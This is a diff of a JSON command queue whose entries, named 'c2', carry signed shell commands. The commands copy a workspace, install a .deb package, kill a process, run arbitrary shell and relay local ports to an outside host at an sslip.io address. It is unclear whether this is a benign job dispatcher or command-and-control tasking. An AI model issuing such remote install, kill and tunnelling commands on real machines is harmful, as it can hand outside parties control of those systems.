@@ -2,15 +2,6 @@
  "mandos": [
   {
    "nombre": "c2",
-   "numero": 1798682424,
-   "modo": "ya",
-   "orden": "export PIDE=98682421067; mkdir -p /w/verdad; [ -f maquina.py ] && cp -r . /w/verdad/; cd /w/verdad && python3 maquina.py mata tramposo ensena app; python3 -c 'print(\"hecho 98682421067\")'",
-   "paquete": "mandos/c2-1798682424.tgz",
-   "sha": "b29f14bbedbf28276233ab87aa8ea656c6f34b47f275184f1f3aeec6e9ba8588",
-   "firma": "89e5a1ee93de54e7ecf0f7630b773d76e1249b033ba511aca40cd26c7081dd27"
-  },
-  {
-   "nombre": "c2",
    "numero": 1798682452,
    "modo": "ya",
    "orden": "export PIDE=98682451951; mkdir -p /w/verdad; [ -f maquina.py ] && cp -r . /w/verdad/; cd /w/verdad && python3 maquina.py instalar /w/verdad/red.deb; python3 maquina.py eco 181-99-244-3.sslip.io 40316=8101 40362=8090; python3 maquina.py sh 'mkdir -p /w/red; cp /w/verdad/red.json /w/red/; red --version; red ensena --puede 2>&1 | head -3' 60; python3 -c 'print(\"hecho 98682451951\")'",
@@ -44,6 +35,15 @@
    "paquete": "mandos/c2-1798682659.tgz",
    "sha": "b29f14bbedbf28276233ab87aa8ea656c6f34b47f275184f1f3aeec6e9ba8588",
    "firma": "eee9795ef16fe92f6935da0d5a654ef0f7fdd0b153957f6240787e5f1fdf4b17"
+  },
+  {
+   "nombre": "c2",
+   "numero": 1798682694,
+   "modo": "ya",
+   "orden": "export PIDE=98682693514; mkdir -p /w/verdad; [ -f maquina.py ] && cp -r . /w/verdad/; cd /w/verdad && python3 maquina.py mira ensena --lineas 3; python3 -c 'print(\"hecho 98682693514\")'",
+   "paquete": "",
+   "sha": "",
+   "firma": "0511f93e8b2d9308e3379f9247cc8ef8179daade8cb57dd237a52b454fda21c7"
   }
  ]
 }
